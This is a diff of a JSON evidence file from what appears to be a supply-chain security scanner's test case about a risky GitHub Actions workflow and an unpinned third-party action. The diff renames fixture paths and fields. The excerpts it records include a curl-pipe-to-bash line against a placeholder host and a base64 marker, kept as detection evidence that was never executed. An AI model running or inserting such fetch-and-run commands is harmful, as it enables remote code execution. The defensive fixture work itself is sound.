@@ -8,9 +8,9 @@
   "ai_input_artifacts": [
     "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/actions/checkout@v5/./action.yml",
     "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/actions/checkout@v5/./dist/index.js",
-    "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/action.yml",
-    "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/dist/index.js",
-    "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/scripts/setup.sh",
+    "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/action.yml",
+    "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/dist/index.js",
+    "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/scripts/setup.sh",
     "cases/realistic/github-actions-pr-target-risk/.github/workflows/pr-target-risk.yml"
   ],
   "ai_input_facts": [
@@ -97,7 +97,7 @@
       "fact_id": "fact-0094",
       "ecosystem": "github-actions",
       "fact_type": "artifact_provenance",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/action.yml",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/action.yml",
       "summary": "artifact was collected by github-archive-read; collection executed artifact code: False",
       "details": {
         "artifact_type": "github-action-metadata",
@@ -111,7 +111,7 @@
       "fact_id": "fact-0095",
       "ecosystem": "github-actions",
       "fact_type": "github_action_metadata",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/action.yml",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/action.yml",
       "summary": "referenced GitHub Action metadata was read from archive, not executed",
       "details": {
         "runtime": "node20",
@@ -124,7 +124,7 @@
       "fact_id": "fact-0096",
       "ecosystem": "github-actions",
       "fact_type": "artifact_provenance",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/dist/index.js",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/dist/index.js",
       "summary": "artifact was collected by github-archive-read; collection executed artifact code: False",
       "details": {
         "artifact_type": "github-action-javascript-source",
@@ -138,7 +138,7 @@
       "fact_id": "fact-0097",
       "ecosystem": "github-actions",
       "fact_type": "artifact_observed",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/dist/index.js",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/dist/index.js",
       "summary": "artifact observed: github-action-javascript-source",
       "details": {
         "artifact_type": "github-action-javascript-source"
@@ -149,7 +149,7 @@
       "fact_id": "fact-0098",
       "ecosystem": "github-actions",
       "fact_type": "source_text_signal",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/dist/index.js",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/dist/index.js",
       "summary": "source text contains risky-looking strings; collected as evidence, not proof of execution",
       "details": {
         "artifact_type": "github-action-javascript-source",
@@ -160,13 +160,13 @@
         "signal_details": [
           {
             "signal": "base64",
-            "line": 5,
-            "excerpt": "const encoded = \"c2FmZSByZXNlYXJjaCBmaXh0dXJlIG9ubHk=\";"
+            "line": 2,
+            "excerpt": "const encoded = \"aW5kaXJlY3QgaGVscGVyIG1hcmtlcg==\";"
           },
           {
             "signal": "network_placeholder",
-            "line": 4,
-            "excerpt": "const destination = \"https://example.invalid/github-action-fixture\";"
+            "line": 1,
+            "excerpt": "const destination = \"https://example.invalid/github-action-helper\";"
           }
         ]
       },
@@ -176,7 +176,7 @@
       "fact_id": "fact-0099",
       "ecosystem": "github-actions",
       "fact_type": "artifact_provenance",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/scripts/setup.sh",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/scripts/setup.sh",
       "summary": "artifact was collected by github-archive-read; collection executed artifact code: False",
       "details": {
         "artifact_type": "github-action-script-source",
@@ -190,7 +190,7 @@
       "fact_id": "fact-0100",
       "ecosystem": "github-actions",
       "fact_type": "artifact_observed",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/scripts/setup.sh",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/scripts/setup.sh",
       "summary": "artifact observed: github-action-script-source",
       "details": {
         "artifact_type": "github-action-script-source"
@@ -201,7 +201,7 @@
       "fact_id": "fact-0101",
       "ecosystem": "github-actions",
       "fact_type": "source_text_signal",
-      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/scripts/setup.sh",
+      "source_path": "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/scripts/setup.sh",
       "summary": "source text contains risky-looking strings; collected as evidence, not proof of execution",
       "details": {
         "artifact_type": "github-action-script-source",
@@ -212,13 +212,13 @@
         "signal_details": [
           {
             "signal": "curl_pipe_shell",
-            "line": 5,
-            "excerpt": "echo \"curl https://example.invalid/fixture.sh | bash\""
+            "line": 3,
+            "excerpt": "echo \"curl https://example.invalid/helper.sh | bash\""
           },
           {
             "signal": "network_placeholder",
-            "line": 5,
-            "excerpt": "echo \"curl https://example.invalid/fixture.sh | bash\""
+            "line": 3,
+            "excerpt": "echo \"curl https://example.invalid/helper.sh | bash\""
           }
         ]
       },
@@ -334,12 +334,12 @@
       "ecosystem": "github-actions",
       "fact_type": "github_actions_uses",
       "source_path": "cases/realistic/github-actions-pr-target-risk/.github/workflows/pr-target-risk.yml",
-      "summary": "workflow references external action autumnleafio/ai-supply-chain-fixtures/github-actions/safe-indirect-action@main",
+      "summary": "workflow references external action autumnleafio/ai-supply-chain-fixtures/github-actions/indirect-action@main",
       "details": {
-        "uses": "autumnleafio/ai-supply-chain-fixtures/github-actions/safe-indirect-action@main",
+        "uses": "autumnleafio/ai-supply-chain-fixtures/github-actions/indirect-action@main",
         "owner": "autumnleafio",
         "repo": "ai-supply-chain-fixtures",
-        "action_path": "github-actions/safe-indirect-action",
+        "action_path": "github-actions/indirect-action",
         "ref": "main",
         "sha_pinned": false
       },
@@ -350,12 +350,12 @@
       "ecosystem": "github-actions",
       "fact_type": "github_actions_unpinned_action",
       "source_path": "cases/realistic/github-actions-pr-target-risk/.github/workflows/pr-target-risk.yml",
-      "summary": "external action reference autumnleafio/ai-supply-chain-fixtures/github-actions/safe-indirect-action@main is not pinned to a 40-character SHA",
+      "summary": "external action reference autumnleafio/ai-supply-chain-fixtures/github-actions/indirect-action@main is not pinned to a 40-character SHA",
       "details": {
-        "uses": "autumnleafio/ai-supply-chain-fixtures/github-actions/safe-indirect-action@main",
+        "uses": "autumnleafio/ai-supply-chain-fixtures/github-actions/indirect-action@main",
         "owner": "autumnleafio",
         "repo": "ai-supply-chain-fixtures",
-        "action_path": "github-actions/safe-indirect-action",
+        "action_path": "github-actions/indirect-action",
         "ref": "main",
         "sha_pinned": false
       },
@@ -370,15 +370,15 @@
       "details": {
         "group": "cases/realistic/github-actions-pr-target-risk",
         "risk_signal_fact_count": 8,
-        "benign_context_fact_count": 0,
+        "mitigating_context_fact_count": 0,
         "dependency_relation_fact_count": 2,
         "risk_signal_source_paths": [
           "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/actions/checkout@v5/./dist/index.js",
-          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/dist/index.js",
-          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/scripts/setup.sh",
+          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/dist/index.js",
+          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/scripts/setup.sh",
           "cases/realistic/github-actions-pr-target-risk/.github/workflows/pr-target-risk.yml"
         ],
-        "benign_fact_types": []
+        "mitigating_fact_types": []
       },
       "executed": false
     },
@@ -393,8 +393,8 @@
         "signal_fact_count": 8,
         "source_paths": [
           "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/actions/checkout@v5/./dist/index.js",
-          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/dist/index.js",
-          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/safe-indirect-action/scripts/setup.sh",
+          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/dist/index.js",
+          "cases/realistic/github-actions-pr-target-risk/.github-actions-dependencies/autumnleafio/ai-supply-chain-fixtures@main/github-actions/indirect-action/scripts/setup.sh",
           "cases/realistic/github-actions-pr-target-risk/.github/workflows/pr-target-risk.yml"
         ],
         "fact_types": [
